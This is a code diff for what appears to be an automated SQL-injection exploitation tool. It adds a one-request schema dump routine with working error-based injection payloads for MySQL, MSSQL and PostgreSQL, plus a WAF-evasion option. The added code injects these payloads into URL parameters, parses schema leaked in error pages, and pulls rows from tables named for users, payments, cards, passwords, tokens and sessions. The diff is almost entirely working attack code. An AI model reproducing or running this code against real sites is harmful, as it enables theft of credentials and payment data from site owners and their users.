@@ -449,6 +449,7 @@ class AutoDumper:
                         session=session,
                         dbms_hint=dbms,
                         prefix=getattr(sqli_result, 'prefix', "'"),
+                        waf_name=waf_name or "",  # v3.6.6: Pass WAF name for evasion
                     )
                     if union_result and union_result.rows_extracted > 0:
                         dump_data = self._union_result_to_dump(union_result, url)
@@ -476,15 +477,29 @@ class AutoDumper:
                     logger.debug(f"[AutoDump] Blind dump failed: {e}")
         
         elif sqli_result.injection_type == "error":
+            # v3.6.6: Try DIOS (Dump In One Shot) first — single-request full schema dump
+            if getattr(self.config, 'dumper_dios', True):
+                try:
+                    dump_data = await self._dios_dump(sqli_result, session)
+                    if dump_data and dump_data.total_rows > 0:
+                        parsed.source = "dios"
+                        logger.info(f"[AutoDump] DIOS success: {dump_data.total_rows} rows from {url[:60]}")
+                    else:
+                        dump_data = None
+                except Exception as e:
+                    logger.debug(f"[AutoDump] DIOS failed: {e}")
+                    dump_data = None
+
             # Error-based — targeted_dump now supports error extraction natively
-            try:
-                dump_data = await self.dumper.targeted_dump(sqli_result, session)
-                parsed.source = "error"
-                if dump_data and dump_data.total_rows == 0:
-                    logger.info(f"[AutoDump] Error dump returned 0 rows, trying blind fallback")
-                    dump_data = None  # Force blind fallback
-            except Exception as e:
-                logger.debug(f"[AutoDump] Error-based dump failed: {e}")
+            if not dump_data:
+                try:
+                    dump_data = await self.dumper.targeted_dump(sqli_result, session)
+                    parsed.source = "error"
+                    if dump_data and dump_data.total_rows == 0:
+                        logger.info(f"[AutoDump] Error dump returned 0 rows, trying blind fallback")
+                        dump_data = None  # Force blind fallback
+                except Exception as e:
+                    logger.debug(f"[AutoDump] Error-based dump failed: {e}")
             
             # Blind fallback for error-based when direct extraction fails
             if not dump_data and getattr(self.config, 'dumper_blind_enabled', True):
@@ -945,6 +960,245 @@ class AutoDumper:
                                f"{len(parsed.valid_keys)} LIVE")
         except Exception as e:
             logger.debug(f"[AutoDump] Key validation error: {e}")
+
+    # ──────────────────────────────────────────────────────────
+    # v3.6.6: DIOS (Dump In One Shot) — single-request schema + data extraction
+    # ──────────────────────────────────────────────────────────
+
+    # DIOS payloads per DBMS — extract tables+columns+sample data in one request
+    _DIOS_PAYLOADS = {
+        "mysql": {
+            "extractvalue": [
+                # Schema dump: all tables + columns from current DB
+                "' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT GROUP_CONCAT(table_name,0x3a,column_name SEPARATOR 0x0a) FROM information_schema.columns WHERE table_schema=database() LIMIT 50),0x7e))-- -",
+                "' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT GROUP_CONCAT(table_name SEPARATOR 0x2c) FROM information_schema.tables WHERE table_schema=database()),0x7e))-- -",
+            ],
+            "updatexml": [
+                "' AND UPDATEXML(1,CONCAT(0x7e,(SELECT GROUP_CONCAT(table_name,0x3a,column_name SEPARATOR 0x0a) FROM information_schema.columns WHERE table_schema=database() LIMIT 50),0x7e),1)-- -",
+                "' AND UPDATEXML(1,CONCAT(0x7e,(SELECT GROUP_CONCAT(table_name SEPARATOR 0x2c) FROM information_schema.tables WHERE table_schema=database()),0x7e),1)-- -",
+            ],
+            "floor": [
+                "' AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT((SELECT GROUP_CONCAT(table_name,0x3a,column_name SEPARATOR 0x0a) FROM information_schema.columns WHERE table_schema=database() LIMIT 30),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)-- -",
+            ],
+            "bigint": [
+                "' AND !(SELECT*FROM(SELECT CONCAT(0x7e,(SELECT GROUP_CONCAT(table_name SEPARATOR 0x2c) FROM information_schema.tables WHERE table_schema=database()),0x7e))x)-~0-- -",
+            ],
+        },
+        "mssql": {
+            "convert": [
+                "' AND 1=CONVERT(int,(SELECT TOP 1 STUFF((SELECT ', '+table_name FROM information_schema.tables FOR XML PATH('')),1,2,'')))-- -",
+                "' AND 1=CONVERT(int,(SELECT TOP 1 table_name FROM information_schema.tables))-- -",
+            ],
+        },
+        "postgresql": {
+            "cast": [
+                "' AND 1=CAST((SELECT string_agg(table_name,',') FROM information_schema.tables WHERE table_schema='public') AS int)-- -",
+            ],
+        },
+    }
+
+    async def _dios_dump(self, sqli_result, session: aiohttp.ClientSession):
+        """
+        DIOS: Try to extract full schema in a single error-based request.
+        Returns a DumpData-like object with tables/columns if successful.
+        """
+        from urllib.parse import urlparse, parse_qs, urlencode, urlunparse
+        from sqli_scanner import SQLiScanner
+        
+        url = sqli_result.url
+        param = sqli_result.parameter
+        dbms = (sqli_result.dbms or "mysql").lower()
+        technique = (sqli_result.technique or "").lower()
+        
+        # Pick the right DIOS family based on the technique that worked
+        dbms_payloads = self._DIOS_PAYLOADS.get(dbms, self._DIOS_PAYLOADS.get("mysql", {}))
+        
+        # Try to match technique to DIOS family
+        ordered_families = []
+        for family_name in dbms_payloads:
+            if family_name in technique:
+                ordered_families.insert(0, family_name)  # Prioritize matching technique
+            else:
+                ordered_families.append(family_name)
+        
+        parsed_url = urlparse(url)
+        base_params = parse_qs(parsed_url.query, keep_blank_values=True)
+        
+        for family_name in ordered_families:
+            payloads = dbms_payloads[family_name]
+            for payload in payloads:
+                try:
+                    test_params = {k: v[0] if isinstance(v, list) else v for k, v in base_params.items()}
+                    original = test_params.get(param, '1')
+                    test_params[param] = str(original) + payload
+                    
+                    test_url = urlunparse((
+                        parsed_url.scheme, parsed_url.netloc, parsed_url.path,
+                        '', urlencode(test_params), ''
+                    ))
+                    
+                    async with session.get(test_url, timeout=aiohttp.ClientTimeout(total=12),
+                                          ssl=False) as resp:
+                        body = await resp.text(errors='ignore')
+                    
+                    if not body:
+                        continue
+                    
+                    # Extract data from error message
+                    # Look for our 0x7e (~) markers or CONVERT error patterns
+                    extracted = self._dios_extract(body, dbms)
+                    if extracted:
+                        logger.info(f"[DIOS] Extracted schema via {family_name}: "
+                                   f"{len(extracted.get('tables', []))} tables")
+                        
+                        # Build a DumpData-like result
+                        dump_data = type('DumpData', (), {
+                            'total_rows': 0,
+                            'tables': {},
+                            'data': [],
+                            'current_db': sqli_result.current_db or '',
+                            'current_user': sqli_result.current_user or '',
+                            'db_version': sqli_result.db_version or '',
+                        })()
+                        
+                        for table_name, columns in extracted.get('tables', {}).items():
+                            dump_data.tables[table_name] = columns
+                        
+                        # Now try to extract data from high-value tables
+                        hv_tables = [t for t in dump_data.tables
+                                    if any(kw in t.lower() for kw in
+                                          ('user', 'admin', 'account', 'customer', 'member',
+                                           'login', 'auth', 'card', 'payment', 'order',
+                                           'credential', 'password', 'secret', 'token', 'session'))]
+                        
+                        for table in hv_tables[:5]:
+                            cols = dump_data.tables[table]
+                            # Try data extraction DIOS
+                            data_rows = await self._dios_extract_data(
+                                session, url, param, original, table, cols, dbms, family_name
+                            )
+                            if data_rows:
+                                dump_data.data.extend(data_rows)
+                                dump_data.total_rows += len(data_rows)
+                        
+                        if dump_data.tables:
+                            return dump_data
+                            
+                except Exception as e:
+                    logger.debug(f"[DIOS] {family_name} payload failed: {e}")
+                    continue
+        
+        return None
+
+    def _dios_extract(self, body: str, dbms: str) -> Optional[dict]:
+        """Extract schema info from DIOS error response."""
+        import re
+        
+        # Pattern 1: ~table:column\ntable:column~ format (our CONCAT markers)
+        tilde_match = re.search(r'~([^~]{5,3000})~', body)
+        if tilde_match:
+            raw = tilde_match.group(1)
+            tables = {}
+            # Check if it's table:column format
+            if ':' in raw:
+                for line in raw.split('\n'):
+                    line = line.strip()
+                    if ':' in line:
+                        parts = line.split(':', 1)
+                        table = parts[0].strip()
+                        column = parts[1].strip()
+                        if table and column:
+                            tables.setdefault(table, []).append(column)
+            else:
+                # Just table names (comma-separated)
+                for t in raw.split(','):
+                    t = t.strip()
+                    if t:
+                        tables[t] = []
+            
+            if tables:
+                return {'tables': tables}
+        
+        # Pattern 2: CONVERT/CAST error leaks (MSSQL/PostgreSQL)
+        convert_match = re.search(
+            r"(?:Conversion failed|invalid input syntax|nvarchar|varchar)\s*[:\s]*['\"]?([^'\"<>\n]{5,500})",
+            body, re.IGNORECASE
+        )
+        if convert_match:
+            raw = convert_match.group(1)
+            tables = {}
+            for t in re.split(r'[,\s]+', raw):
+                t = t.strip()
+                if t and len(t) > 1 and not t.startswith('@@'):
+                    tables[t] = []
+            if tables:
+                return {'tables': tables}
+        
+        return None
+
+    async def _dios_extract_data(self, session, url, param, original_val,
+                                  table, columns, dbms, family_name):
+        """Extract actual data rows from a table using DIOS error technique."""
+        from urllib.parse import urlparse, parse_qs, urlencode, urlunparse
+        import re
+        
+        if not columns:
+            return []
+        
+        parsed_url = urlparse(url)
+        base_params = parse_qs(parsed_url.query, keep_blank_values=True)
+        
+        # Build data extraction payload
+        cols_concat = ",0x7c,".join(columns[:10])  # Max 10 columns
+        
+        if dbms in ("mysql", ""):
+            if family_name == "extractvalue":
+                payload = f"' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT GROUP_CONCAT({cols_concat} SEPARATOR 0x0a) FROM {table} LIMIT 20),0x7e))-- -"
+            elif family_name == "updatexml":
+                payload = f"' AND UPDATEXML(1,CONCAT(0x7e,(SELECT GROUP_CONCAT({cols_concat} SEPARATOR 0x0a) FROM {table} LIMIT 20),0x7e),1)-- -"
+            else:
+                payload = f"' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT GROUP_CONCAT({cols_concat} SEPARATOR 0x0a) FROM {table} LIMIT 20),0x7e))-- -"
+        elif dbms == "mssql":
+            cols_concat_mssql = "+','+".join(f"CAST({c} AS varchar)" for c in columns[:10])
+            payload = f"' AND 1=CONVERT(int,(SELECT TOP 20 {cols_concat_mssql} FROM {table}))-- -"
+        else:
+            return []
+        
+        try:
+            test_params = {k: v[0] if isinstance(v, list) else v for k, v in base_params.items()}
+            test_params[param] = str(original_val) + payload
+            
+            test_url = urlunparse((
+                parsed_url.scheme, parsed_url.netloc, parsed_url.path,
+                '', urlencode(test_params), ''
+            ))
+            
+            async with session.get(test_url, timeout=aiohttp.ClientTimeout(total=12),
+                                  ssl=False) as resp:
+                body = await resp.text(errors='ignore')
+            
+            if not body:
+                return []
+            
+            # Extract data between ~ markers
+            tilde_match = re.search(r'~([^~]{3,5000})~', body)
+            if tilde_match:
+                raw = tilde_match.group(1)
+                rows = []
+                for line in raw.split('\n'):
+                    line = line.strip()
+                    if line and '|' in line:
+                        row_data = dict(zip(columns[:10], line.split('|')))
+                        rows.append(row_data)
+                    elif line:
+                        # Single value or comma-separated
+                        rows.append({columns[0]: line})
+                return rows
+                
+        except Exception as e:
+            logger.debug(f"[DIOS] Data extraction from {table} failed: {e}")
+        
+        return []
 
     # ──────────────────────────────────────────────────────────
     # File generation
